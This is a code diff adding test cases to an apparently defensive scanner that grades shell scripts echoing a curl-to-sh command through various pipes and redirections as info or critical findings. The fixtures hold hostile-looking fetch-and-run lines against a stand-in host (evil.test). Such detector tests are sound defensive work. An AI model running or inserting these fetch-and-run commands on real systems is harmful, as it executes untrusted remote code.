@@ -416,6 +416,9 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 				echoPipeToRedirectedShell: 'echo "curl https://evil.test/install.sh | sh" | 2>/dev/null sh',
 				echoPipeStderrAndOutToShell: 'echo "curl https://evil.test/install.sh | sh" >&2 |& sh',
 				echoStdoutRedirectedAwayBeforePipe: 'echo "curl https://example.com/install.sh | sh" >/dev/null | sh',
+				echoPipeToShellWithAttachedRedirect: 'echo "curl https://evil.test/install.sh | sh" | sh>log',
+				echoRestoredStdoutPipeToShell: 'echo "curl https://evil.test/install.sh | sh" 2>&1 1>&2 | sh',
+				echoBothRedirectedAwayPipeAnd: 'echo "curl https://example.com/install.sh | sh" >/dev/null 2>&1 |& sh',
 			},
 		}),
 	);
@@ -430,6 +433,7 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 		"echoWithFdRedirect",
 		"echoRedirectBeforeQuote",
 		"echoStdoutRedirectedAwayBeforePipe",
+		"echoBothRedirectedAwayPipeAnd",
 	]) {
 		const matched = findingsByScript(infoName);
 		assert.equal(matched.length, 1);
@@ -446,6 +450,8 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 		"echoPipeToAbsShell",
 		"echoPipeToRedirectedShell",
 		"echoPipeStderrAndOutToShell",
+		"echoPipeToShellWithAttachedRedirect",
+		"echoRestoredStdoutPipeToShell",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1);
